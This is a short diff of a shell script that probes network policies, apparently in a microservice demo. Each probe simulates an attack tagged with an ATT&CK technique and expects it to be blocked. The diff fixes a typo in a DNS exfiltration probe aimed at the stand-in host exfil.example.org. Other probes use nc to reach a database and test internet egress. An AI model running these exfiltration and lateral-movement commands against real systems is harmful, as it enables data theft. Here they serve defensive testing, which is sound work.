@@ -18,4 +18,4 @@ probe() {
 probe "A1 cart database" "nc -z -w 3 $DB_HOST $DB_PORT" # Connect to cart DB (T1210) -> BLOCKED with L3/4
 probe "A2 unrelated route" "curl -sf $OTHER_URL" # Call a service UI never used (T1046) -> BLOCKED with L7 (Since /topology remains so we still need ui - orders connection)
 probe "A3 internet egress" "curl -m 5 -sI https://example.com" # Reach the Internet for exfil (T1048) -> BLOCKED with L3/4
-probe "A4 DNS exfiltration" "dig x\$(data +%s).exfil.example.org | grep -qE 'status: (NOERROR|NXDOMAIN)'" # Send data out inside DNS queries -> BLOCKED with FQDN
+probe "A4 DNS exfiltration" "dig x\$(date +%s).exfil.example.org | grep -qE 'status: (NOERROR|NXDOMAIN)'" # Send data out inside DNS queries -> BLOCKED with FQDN
